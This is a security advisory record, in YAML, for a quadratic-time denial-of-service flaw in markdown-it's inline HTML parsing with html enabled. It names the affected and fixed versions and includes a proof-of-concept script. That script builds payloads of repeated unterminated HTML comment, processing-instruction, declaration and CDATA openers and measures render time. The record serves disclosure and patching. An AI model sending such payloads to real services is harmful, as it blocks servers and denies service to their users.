@@ -1,0 +1,301 @@
+advisory_id: GHSA-vfgh-jcmw-g37q
+datasource_id: github_osv/GHSA-vfgh-jcmw-g37q
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-vfgh-jcmw-g37q/GHSA-vfgh-jcmw-g37q.json
+aliases:
+  - CVE-2026-111766
+summary: |
+  markdown-it: Quadratic-time denial of service in inline HTML parsing with html enabled
+  ### Summary
+
+  With `html: true`, markdown-it takes quadratic time to parse repeated unterminated HTML constructs inside a paragraph. This affects HTML comments (`<!--`), processing instructions (`<?`), declarations (`<!A`), and CDATA sections (`<![CDATA[`).
+
+  An attacker-controlled input of a few hundred kilobytes can block the Node.js event loop for seconds or tens of seconds. The default configuration has HTML disabled, but the `commonmark` preset enables it.
+
+  The issue was reported against the published `markdown-it@15.0.2` package on Node.js 20 and reproduced on the current source with Node.js 24.16.0.
+
+  ### Details
+
+  `src/rules_inline/text.ts` treats `<` as a terminator, causing the inline parser to attempt the HTML rule at successive HTML construct openers.
+
+  With HTML enabled, `src/rules_inline/html_inline.ts` applies an anchored regular expression to the remaining input:
+
+  ```js
+  const match = state.src.slice(pos).match(HTML_TAG_RE)
+  ```
+
+  The comment, processing instruction, declaration, and CDATA alternatives in `src/common/html_re.ts` scan the remaining input for their respective terminators: `-->`, `?>`, `>`, and `]]>`.
+
+  When the terminator is absent, matching fails. Parsing eventually reaches the next opener and scans an overlapping suffix again. Repeating this across the paragraph produces quadratic total work. For these inputs, the problem is repeated scanning across separate matches.
+
+  The payload must reach inline parsing. Prefixing it with `x ` keeps it inside a paragraph. Starting a line directly with one of these constructs instead invokes HTML block parsing, which does not exhibit the same repeated inline scans for these payloads.
+
+  The existing `unclosed <!--` test in `test/markdown-it/pathological.test.mjs` already contains a reproducer:
+
+  ```js
+  '</' + '<!--'.repeat(100000)
+  ```
+
+  However, it runs with default options, where HTML is disabled.
+
+  A fix should avoid repeated searches for absent terminators across all four affected alternatives, for example by caching failed searches on the inline state. Fixing only the comment alternative leaves the other three cases affected. Regression coverage should exercise all four with `html: true`.
+
+  The original report was submitted by [@JarLob](https://github.com/JarLob). It credits the [GitHub Security Lab Taskflow Agent](https://github.com/GitHubSecurityLab/seclab-taskflow-agent) as part of the [GitHub Secure Open Source Fund](https://github.com/open-source/github-secure-open-source-fund).
+
+  ### Proof of concept
+
+  Install the affected package in an empty directory:
+
+  ```sh
+  npm install markdown-it@15.0.2
+  ```
+
+  Save the following as `poc.mjs` and run `node poc.mjs`:
+
+  ```js
+  import MarkdownIt from 'markdown-it'
+  import { performance } from 'node:perf_hooks'
+
+  const mdHtml = new MarkdownIt({ html: true })
+  const mdDefault = new MarkdownIt()
+  const sizes = [8000, 16000, 32000, 64000]
+
+  function measure(md, src) {
+    const start = performance.now()
+    md.render(src)
+    return (performance.now() - start).toFixed(1)
+  }
+
+  const variants = {
+    comment: '<!--',
+    processing: '<?x',
+    declaration: '<!A',
+    cdata: '<![CDATA['
+  }
+
+  for (const [name, opener] of Object.entries(variants)) {
+    console.log(`\n${name}`)
+    for (const n of sizes) {
+      const src = 'x ' + opener.repeat(n)
+      console.log({
+        n,
+        bytes: Buffer.byteLength(src),
+        ms: measure(mdHtml, src)
+      })
+    }
+  }
+
+  const n = sizes.at(-1)
+  const controls = {
+    'HTML disabled': [mdDefault, 'x ' + '<!--'.repeat(n)],
+    'Closed comments': [mdHtml, 'x ' + '<!---->'.repeat(n)],
+    'HTML block': [mdHtml, '<!--'.repeat(n)],
+    'Plain text': [mdHtml, 'x ' + 'abcd'.repeat(n)]
+  }
+
+  for (const [name, [md, src]] of Object.entries(controls)) {
+    console.log({ control: name, ms: measure(md, src) })
+  }
+
+  const repoPayload = '</' + '<!--'.repeat(100000)
+  console.log({
+    payload: 'Existing pathological test',
+    htmlFalseMs: measure(mdDefault, repoPayload),
+    htmlTrueMs: measure(mdHtml, repoPayload)
+  })
+  ```
+
+  Measurements from the original report on `markdown-it@15.0.2`, Node.js 20:
+
+  | Construct | 8,000 repetitions | 64,000 repetitions |
+  | --- | ---: | ---: |
+  | Comment | 170 ms | 8,799 ms |
+  | Processing instruction | 26 ms | 1,566 ms |
+  | Declaration | 93 ms | 5,628 ms |
+  | CDATA | 119 ms | 4,179 ms |
+
+  An eightfold increase in repetitions produces approximately 35–60 times the execution time, consistent with quadratic growth becoming dominant.
+
+  For the comment payload at 64,000 repetitions:
+
+  - HTML disabled: 25 ms.
+  - Closed comments: 29 ms.
+  - Payload at the start of an HTML block: 1 ms.
+  - Plain text: 1 ms.
+
+  The existing pathological-test payload with 100,000 comment openers took 33 ms with HTML disabled and 21,030 ms with HTML enabled. A separate comment payload with 128,000 repetitions, approximately 500 KiB, took 32,847 ms.
+
+  Exact timings depend on the runtime and hardware.
+
+  ### Impact
+
+  This is an availability issue affecting applications that render attacker-controlled Markdown with `html: true`, including applications using the `commonmark` preset.
+
+  On Node.js, a synchronous `render()` call can occupy a CPU core and block the event loop for seconds or tens of seconds, delaying other requests handled by the same process. Repeated submissions can cause denial of service. Browser applications can similarly become unresponsive when rendering on the main thread.
+
+  Sanitizing the generated HTML afterwards does not prevent the issue because the expensive processing occurs during Markdown rendering.
+
+  The default configuration, with HTML disabled, is unaffected by these payloads. Disabling HTML or limiting input size can reduce exposure while a fix is prepared.
+
+  The reported affected release is `15.0.2`; the full affected version range has not been established.
+impacted_packages:
+  - purl: pkg:npm/markdown-it
+    affected_versions: vers:npm/<14.3.3
+    fixed_versions: vers:npm/14.3.3
+    affected_packages:
+      - pkg:npm/markdown-it@2.0.0
+      - pkg:npm/markdown-it@2.1.0
+      - pkg:npm/markdown-it@2.1.1
+      - pkg:npm/markdown-it@2.1.2
+      - pkg:npm/markdown-it@2.1.3
+      - pkg:npm/markdown-it@2.2.0
+      - pkg:npm/markdown-it@2.2.1
+      - pkg:npm/markdown-it@3.0.0
+      - pkg:npm/markdown-it@3.0.1
+      - pkg:npm/markdown-it@3.0.2
+      - pkg:npm/markdown-it@3.0.3
+      - pkg:npm/markdown-it@3.0.4
+      - pkg:npm/markdown-it@3.0.5
+      - pkg:npm/markdown-it@3.0.6
+      - pkg:npm/markdown-it@3.0.7
+      - pkg:npm/markdown-it@3.1.0
+      - pkg:npm/markdown-it@4.0.0
+      - pkg:npm/markdown-it@4.0.1
+      - pkg:npm/markdown-it@4.0.2
+      - pkg:npm/markdown-it@4.0.3
+      - pkg:npm/markdown-it@4.1.0
+      - pkg:npm/markdown-it@4.1.1
+      - pkg:npm/markdown-it@4.1.2
+      - pkg:npm/markdown-it@4.2.0
+      - pkg:npm/markdown-it@4.2.1
+      - pkg:npm/markdown-it@4.2.2
+      - pkg:npm/markdown-it@4.3.0
+      - pkg:npm/markdown-it@4.3.1
+      - pkg:npm/markdown-it@4.4.0
+      - pkg:npm/markdown-it@5.0.0
+      - pkg:npm/markdown-it@5.0.1
+      - pkg:npm/markdown-it@5.0.2
+      - pkg:npm/markdown-it@5.0.3
+      - pkg:npm/markdown-it@5.1.0
+      - pkg:npm/markdown-it@6.0.0
+      - pkg:npm/markdown-it@6.0.1
+      - pkg:npm/markdown-it@6.0.2
+      - pkg:npm/markdown-it@6.0.3
+      - pkg:npm/markdown-it@6.0.4
+      - pkg:npm/markdown-it@6.0.5
+      - pkg:npm/markdown-it@6.1.0
+      - pkg:npm/markdown-it@6.1.1
+      - pkg:npm/markdown-it@7.0.0
+      - pkg:npm/markdown-it@7.0.1
+      - pkg:npm/markdown-it@8.0.0
+      - pkg:npm/markdown-it@8.0.1
+      - pkg:npm/markdown-it@8.1.0
+      - pkg:npm/markdown-it@8.2.0
+      - pkg:npm/markdown-it@8.2.1
+      - pkg:npm/markdown-it@8.2.2
+      - pkg:npm/markdown-it@8.3.0
+      - pkg:npm/markdown-it@8.3.1
+      - pkg:npm/markdown-it@8.3.2
+      - pkg:npm/markdown-it@8.4.0
+      - pkg:npm/markdown-it@8.4.1
+      - pkg:npm/markdown-it@8.4.2
+      - pkg:npm/markdown-it@9.0.0
+      - pkg:npm/markdown-it@9.0.1
+      - pkg:npm/markdown-it@9.1.0
+      - pkg:npm/markdown-it@10.0.0
+      - pkg:npm/markdown-it@11.0.0
+      - pkg:npm/markdown-it@11.0.1
+      - pkg:npm/markdown-it@12.0.0
+      - pkg:npm/markdown-it@12.0.1
+      - pkg:npm/markdown-it@12.0.2
+      - pkg:npm/markdown-it@12.0.3
+      - pkg:npm/markdown-it@12.0.4
+      - pkg:npm/markdown-it@12.0.5
+      - pkg:npm/markdown-it@12.0.6
+      - pkg:npm/markdown-it@12.1.0
+      - pkg:npm/markdown-it@12.2.0
+      - pkg:npm/markdown-it@12.3.0
+      - pkg:npm/markdown-it@12.3.1
+      - pkg:npm/markdown-it@12.3.2
+      - pkg:npm/markdown-it@13.0.0
+      - pkg:npm/markdown-it@13.0.1
+      - pkg:npm/markdown-it@13.0.2
+      - pkg:npm/markdown-it@14.0.0
+      - pkg:npm/markdown-it@14.1.0
+      - pkg:npm/markdown-it@14.1.1
+      - pkg:npm/markdown-it@14.2.0
+      - pkg:npm/markdown-it@14.3.0
+      - pkg:npm/markdown-it@14.3.1
+      - pkg:npm/markdown-it@14.3.2
+    fixed_packages:
+      - pkg:npm/markdown-it@14.3.3
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:npm/markdown-it
+    affected_versions: vers:npm/>=15.0.0|<15.0.3
+    fixed_versions: vers:npm/15.0.3
+    affected_packages:
+      - pkg:npm/markdown-it@15.0.0
+      - pkg:npm/markdown-it@15.0.1
+      - pkg:npm/markdown-it@15.0.2
+    fixed_packages:
+      - pkg:npm/markdown-it@15.0.3
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/markdown-it/markdown-it
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/markdown-it/markdown-it
+        commit: d99f48839d37af6fd8a2617516c43dab90755503
+        patch_text:
+      - vcs_url: https://github.com/markdown-it/markdown-it
+        commit: 928bc8c11ded60181c0e7fc5aa954eec582e8e79
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '3.7'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:L
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-vfgh-jcmw-g37q/GHSA-vfgh-jcmw-g37q.json
+  - score: LOW
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-407
+  - CWE-400
+references:
+  - url: https://github.com/markdown-it/markdown-it
+    reference_type:
+    reference_id:
+  - url: https://github.com/markdown-it/markdown-it/commit/928bc8c11ded60181c0e7fc5aa954eec582e8e79
+    reference_type:
+    reference_id:
+  - url: https://github.com/markdown-it/markdown-it/commit/d99f48839d37af6fd8a2617516c43dab90755503
+    reference_type:
+    reference_id:
+  - url: https://github.com/markdown-it/markdown-it/releases/tag/14.3.3
+    reference_type:
+    reference_id:
+  - url: https://github.com/markdown-it/markdown-it/releases/tag/15.0.3
+    reference_type:
+    reference_id:
+  - url: https://github.com/markdown-it/markdown-it/security/advisories/GHSA-vfgh-jcmw-g37q
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-111766
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-20 20:08:19+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '3.3'
+  risk_score: '1.6'
